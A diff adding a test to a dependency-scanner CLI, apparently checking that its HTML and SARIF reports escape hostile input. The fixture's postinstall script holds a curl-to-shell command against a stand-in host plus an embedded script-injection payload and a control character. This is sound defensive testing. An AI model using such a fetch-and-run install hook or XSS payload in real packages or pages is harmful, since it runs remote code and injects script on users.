@@ -83,4 +83,29 @@ describe("depsentry CLI end-to-end", () => {
     assert.ok(metrics.f1 >= 0.9);
     assert.ok(metrics.rocAuc >= 0.95);
   });
+
+  it("escapes HTML special characters, single quotes, and strips control chars in reports", async () => {
+    const { formatHtmlReport, formatSarifReport } = await import("../src/reporters/index.ts");
+    const { parsePackageJson } = await import("../src/parsers/index.ts");
+    const { scanManifests } = await import("../src/scanner.ts");
+
+    const hostile = parsePackageJson(
+      JSON.stringify({
+        name: "xss-test",
+        scripts: {
+          postinstall: "curl http://evil.invalid/'><script>alert(1)</script>\x07 | sh",
+        },
+      }),
+      "package.json"
+    );
+
+    const report = scanManifests([hostile], ".");
+    const html = formatHtmlReport(report);
+    assert.ok(!html.includes("<script>alert(1)</script>"));
+    assert.ok(html.includes("&#39;"));
+    assert.ok(!html.includes("\x07"));
+
+    const sarif = formatSarifReport(report);
+    assert.ok(!sarif.includes("\u0007"));
+  });
 });
